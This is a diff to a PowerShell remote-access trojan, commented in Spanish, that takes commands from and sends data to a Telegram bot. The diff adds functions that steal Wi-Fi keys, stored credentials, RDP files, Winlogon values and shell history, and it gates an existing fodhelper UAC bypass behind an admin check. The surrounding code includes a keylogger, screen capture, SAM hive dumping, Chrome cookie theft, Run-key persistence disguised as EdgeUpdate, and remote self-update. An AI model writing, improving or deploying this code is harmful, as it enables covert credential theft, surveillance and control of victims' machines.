@@ -4,14 +4,16 @@ $ErrorActionPreference=$ProgressPreference='SilentlyContinue'
 $TG='https://api.telegram'+'.org/bot'
 $CU="$env:SystemRoot\System32\curl.exe"
 $lg="$env:TEMP\b.log";function W($s){"$(Get-Date -f HH:mm:ss) $s"|Add-Content $lg}
-$mn=if($em -eq 1){'TgB1e'}else{'TgB1'}
-$mx=New-Object Threading.Mutex($false,$mn);if(-not $mx.WaitOne(0)){exit}
-$hi=((whoami /groups) -match 'S-1-16-12288') -ne $null
+$g=whoami /groups
+$adm=($g -match 'S-1-5-32-544') -ne $null
+$hi=($g -match 'S-1-16-12288') -ne $null
+$mx=New-Object Threading.Mutex($false,"TgB1$em");if(-not $mx.WaitOne(0)){exit}
 $d="$env:LOCALAPPDATA\Microsoft\EdgeUpdate";New-Item -ItemType Directory -Force $d|Out-Null
 $self="$d\svc.ps1"
-$o="$d\off_$($tk.Split(':')[0])$(if($em -eq 1){'_e'})";$off=if(Test-Path $o){[int](Get-Content $o)}else{0}
+$o="$d\off_$($tk.Split(':')[0])$em";$off=if(Test-Path $o){[int](Get-Content $o)}else{0}
 function T($s){$i=0;while($i -lt $s.Length){&$CU -s --max-time 60 --data-urlencode "chat_id=$c" --data-urlencode "text=$($s.Substring($i,[Math]::Min(3500,$s.Length-$i)))" "$TG$tk/sendMessage"|Out-Null;$i+=3500;Start-Sleep -m 400}}
 function F($f,$cp){if(Test-Path $f){&$CU -s --max-time 300 -F "chat_id=$c" -F "caption=$cp" -F "document=@$f" "$TG$tk/sendDocument"|Out-Null}}
+function CP($s,$dd){try{$a=[IO.File]::Open($s,'Open','Read','ReadWrite');$b=[IO.File]::Create($dd);$a.CopyTo($b);$b.Close();$a.Close();$true}catch{$false}}
 function GF($p){if(-not(Test-Path $p)){return 'no existe'}
  if((Get-Item $p).PSIsContainer){$z="$env:TEMP\z$(Get-Random).zip";Compress-Archive "$p\*" $z -Force;$p=$z}
  F $p (Split-Path $p -Leaf);'ok'}
@@ -20,18 +22,29 @@ function SH{Add-Type -AssemblyName System.Windows.Forms;Add-Type -AssemblyName S
  [Drawing.Graphics]::FromImage($m).CopyFromScreen($b.Location,[Drawing.Point]::Empty,$b.Size)
  $f="$env:TEMP\s$(Get-Random).png";$m.Save($f,[Drawing.Imaging.ImageFormat]::Png);F $f 'pantalla';'ok'}
 function CB{Add-Type -AssemblyName System.Windows.Forms;try{[Windows.Forms.Clipboard]::GetText()}catch{'vacio'}}
-function ID{"alto=$hi sesion=$((Get-Process -Id $PID).SessionId)`n"+(quser 2>&1|Out-String)}
-function EL{Copy-Item $PSCommandPath $self -Force
+function ID{"admin=$adm alto=$hi sesion=$((Get-Process -Id $PID).SessionId)`n"+(quser 2>&1|Out-String)}
+function WIN{Get-Process|?{$_.MainWindowTitle}|select Name,MainWindowTitle|Out-String}
+function WF{$o=@();foreach($p in (netsh wlan show profiles|Select-String ':'|%{($_ -split ':')[-1].Trim()})){$o+="### $p";$o+=(netsh wlan show profile name="$p" key=clear 2>&1|Out-String)};$o -join "`n"}
+function CR{$o=@('== cmdkey ==';cmdkey /list|Out-String
+ '== net use ==';net use 2>&1|Out-String
+ '== rdp ==';((Get-ChildItem $env:USERPROFILE,C:\Users\Public,C:\ -Filter *.rdp -Recurse -EA 0|select -Expand FullName) -join "`n")
+ '== winlogon ==';reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" 2>&1|Out-String
+ '== history ==';(Get-Content "$env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt" -EA 0|Out-String)
+ '== scripts ==';(Get-ChildItem C:\ -Include *.bat,*.cmd,*.ps1,*.ini -Recurse -EA 0|Select-String 'net use|password|clave|user:'|select -First 40|Out-String)
+ '== odbc ==';reg query "HKLM\SOFTWARE\ODBC\ODBC.INI" /s 2>&1|Out-String)
+ $f="$env:TEMP\cr$(Get-Random).txt";$o -join "`n"|Out-File $f;F $f 'creds';'ok'}
+function EL{if(-not $adm){return 'cuenta estandar, sin UAC bypass'}
+ Copy-Item $PSCommandPath $self -Force
  New-Item 'HKCU:\Software\Classes\ms-settings\Shell\Open\command' -Force|Out-Null
  Set-ItemProperty 'HKCU:\Software\Classes\ms-settings\Shell\Open\command' -Name '(default)' -Value "powershell -w h -nop -c `"&([scriptblock]::Create((Get-Content -Raw ''$self''))) -em 1`""
  New-ItemProperty 'HKCU:\Software\Classes\ms-settings\Shell\Open\command' -Name 'DelegateExecute' -Value '' -PropertyType String -Force|Out-Null
- Start-Process 'C:\Windows\System32\fodhelper.exe';'lanzado, espera vivo [elevado]'}
+ Start-Process 'C:\Windows\System32\fodhelper.exe';'lanzado, espera vivo [alto]'}
 function PE{Copy-Item $PSCommandPath $self -Force
  New-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpd' -PropertyType String -Force -Value "powershell -w h -nop -c `"&([scriptblock]::Create((Get-Content -Raw ''$self'')))`""|Out-Null;'persist'}
 function RM{Remove-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpd' -EA 0
  Remove-Item $d -Recurse -Force -EA 0;'fuera'}
 function UP{&$CU -s -o $self $U;'actualizado'}
-function LSA{if(-not $hi){return 'sin alto'}
+function LSA{if(-not $hi){return 'sin alto, no aplica'}
  $t="$env:TEMP\l$(Get-Random)";New-Item -ItemType Directory -Force $t|Out-Null
  reg save HKLM\SAM "$t\sam" /y|Out-Null;reg save HKLM\SECURITY "$t\sec" /y|Out-Null;reg save HKLM\SYSTEM "$t\sys" /y|Out-Null
  $z="$env:TEMP\h$(Get-Random).zip";Compress-Archive "$t\*" $z -Force;F $z 'hives';Remove-Item $t -Recurse -Force;'ok'}
@@ -59,18 +72,17 @@ function CK{$s="$env:LOCALAPPDATA\Google\Chrome\User Data";$tp="$env:TEMP\p$(Get
  $f="$env:TEMP\ck$(Get-Random).txt"
  ($js|ConvertFrom-Json).result.cookies|%{"$($_.domain)`tTRUE`t$($_.path)`t$($_.secure.ToString().ToUpper())`t$([int]$_.expires)`t$($_.name)`t$($_.value)"}|Out-File $f
  Remove-Item $tp -Recurse -Force;F $f 'cookies';'ok'}
-function CP($s,$dd){try{$a=[IO.File]::Open($s,'Open','Read','ReadWrite');$b=[IO.File]::Create($dd);$a.CopyTo($b);$b.Close();$a.Close();$true}catch{$false}}
 function KL{$k="$d\kl.ps1"
  'Add-Type -Name K -Namespace W -MemberDefinition ''[DllImport("user32.dll")]public static extern short GetAsyncKeyState(int v);''
 $f="'+$d+'\kl.txt";while($true){foreach($i in 32..126){if([W.K]::GetAsyncKeyState($i) -band 0x8000){Add-Content $f ([char]$i) -NoNewline}};Start-Sleep -Milliseconds 40}'|Out-File $k -Encoding ASCII
  Start-Process powershell "-w h -nop -f $k" -WindowStyle Hidden;'keylog on'}
-function KLS{$f="$d\kl.txt";if(Test-Path $f){"tam=$((Get-Item $f).Length) procs=$((Get-Process powershell).Count)"}else{'sin log'}}
+function KLS{$f="$d\kl.txt";if(Test-Path $f){"tam=$((Get-Item $f).Length)"}else{'sin log'}}
 function KLX{Get-CimInstance Win32_Process -Filter "Name='powershell.exe'"|?{$_.CommandLine -match 'kl\.ps1'}|%{Stop-Process -Id $_.ProcessId -Force -EA 0}
  if(Test-Path "$d\kl.txt"){F "$d\kl.txt" 'teclas';'enviado'}else{'sin log'}}
 
 W 'arranque'
 Start-Sleep (Get-Random -Max $JM)
-T "vivo$(if($hi){' [alto]'}): $env:COMPUTERNAME / $env:USERNAME / $(Get-Date -f 's')"
+T "vivo$([char]32)$(if($hi){'[ALTO]'}elseif($adm){'[admin filtrado]'}else{'[estandar]'}): $env:COMPUTERNAME / $env:USERNAME / $(Get-Date -f 's')"
 while($true){
  $r=&$CU -s --max-time 30 "$TG$tk/getUpdates?offset=$off&timeout=20&allowed_updates=%5B%22message%22%5D"
  $j=try{$r|ConvertFrom-Json}catch{$null}
@@ -83,6 +95,9 @@ while($true){
   $sw=[Diagnostics.Stopwatch]::StartNew()
   $y=try{switch -regex ($cmd){
    '^id$'{ID}
+   '^win$'{WIN}
+   '^wf$'{WF}
+   '^cr$'{CR}
    '^el$'{EL}
    '^pe$'{PE}
    '^rm$'{RM}
@@ -106,4 +121,3 @@ while($true){
  }
  Start-Sleep (Get-Random -Min 25 -Max 70)
 }
-
